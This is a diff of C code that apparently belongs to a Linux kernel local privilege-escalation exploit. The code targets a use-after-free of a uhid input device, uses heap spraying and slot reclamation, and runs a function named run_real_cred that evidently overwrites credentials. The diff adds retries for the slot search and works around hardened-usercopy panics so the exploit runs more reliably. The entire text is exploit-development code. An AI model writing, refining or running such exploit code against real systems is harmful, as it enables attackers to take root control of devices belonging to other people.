@@ -4394,36 +4394,55 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
         /* 1. Bootstrap pinned to the target CPU: UHID_DESTROY frees the
          * touch input_dev synchronously on this CPU, so the burst lands on
          * the freed slot without cross-CPU guessing. */
-        if (pchain_first(&pa, p0, EV_PWR, (unsigned)((p0 >> 16) & 0xffff),
-                         (int)(p0 >> 32), spray_n, spread_ms) < 0) {
-            abort_armed_and_park("bootstrap fire failed");
-        }
-        for (i = 0; i < 12 && !ok; i++) {
-            if (pc_write(&pa, base + UHID_HEAD_OFF, 0x17,
-                         (int)(p0 & 0xffffffff), spray_n) < 0)
-                break;
-            {
-                /* Short read (n+1 bytes) instead of a full 4380-byte
-                 * uhid_event: the kernel-side length is min(count,
-                 * sizeof(uhid_event)) and a stale outq[0] still pointing at a
-                 * kmalloc-2k input_dev makes that copy abort in hardened
-                 * usercopy (kernel BUG at mm/usercopy.c:101 -- 5 same-hash
-                 * COMM=tool panics).  Only buf0 is compared below, so 8 bytes
-                 * are enough. */
-                int orc = outq_read_n(a, buf, 8);
-
-                PLOG("selfcell outq_read=%d buf0=%#llx\n", orc,
-                     *(unsigned long long *)buf);
-                if (orc != 0)
+        /* A hit in the oracle only proves the slot was reclaimed once.  The
+         * self-cell write proves the chain actually points at our uhid object;
+         * when it reads back a string (event3/event1) the slot we picked was
+         * wrong.  Redo the slot search a few times instead of continuing into
+         * guaranteed read failures. */
+        for (int sc_try = 0; ; sc_try++) {
+            ok = 0;
+            if (pchain_first(&pa, p0, EV_PWR, (unsigned)((p0 >> 16) & 0xffff),
+                             (int)(p0 >> 32), spray_n, spread_ms) < 0) {
+                if (sc_try < 2) {
+                    PLOG("bootstrap fire failed; retrying slot search (%d/3)\n",
+                         sc_try + 1);
                     continue;
+                }
+                abort_armed_and_park("bootstrap fire failed");
             }
-            ok = *(unsigned long long *)buf == p0;
-        }
-        if (!ok) {
-            PLOG("self cell mismatch got=%#llx want=%#llx (continuing)\n",
-                 *(unsigned long long *)buf, p0);
-            printf("[!] self cell unverified (got=%#llx want=%#llx); continuing\n",
-                   *(unsigned long long *)buf, p0);
+            for (i = 0; i < 12 && !ok; i++) {
+                if (pc_write(&pa, base + UHID_HEAD_OFF, 0x17,
+                             (int)(p0 & 0xffffffff), spray_n) < 0)
+                    break;
+                {
+                    /* Short read (n+1 bytes) instead of a full 4380-byte
+                     * uhid_event: the kernel-side length is min(count,
+                     * sizeof(uhid_event)) and a stale outq[0] still pointing at a
+                     * kmalloc-2k input_dev makes that copy abort in hardened
+                     * usercopy (kernel BUG at mm/usercopy.c:101 -- 5 same-hash
+                     * COMM=tool panics).  Only buf0 is compared below, so 8 bytes
+                     * are enough. */
+                    int orc = outq_read_n(a, buf, 8);
+
+                    PLOG("selfcell outq_read=%d buf0=%#llx\n", orc,
+                         *(unsigned long long *)buf);
+                    if (orc != 0)
+                        continue;
+                }
+                ok = *(unsigned long long *)buf == p0;
+            }
+            if (ok)
+                break;
+            PLOG("self cell mismatch got=%#llx want=%#llx; retry slot search (%d/3)\n",
+                 *(unsigned long long *)buf, p0, sc_try + 1);
+            printf("[!] self cell unverified (got=%#llx want=%#llx); retry slot search (%d/3)\n",
+                   *(unsigned long long *)buf, p0, sc_try + 1);
+            if (sc_try + 1 >= 3) {
+                abort_armed_and_park("self cell unverified after slot retries");
+            }
+            g_outq_primed = 0;
+            g_spread_ms = spread_ms;
+            usleep(20000);
         }
         memcpy(prev, buf, sizeof(prev));
         g_spread_ms = 0;
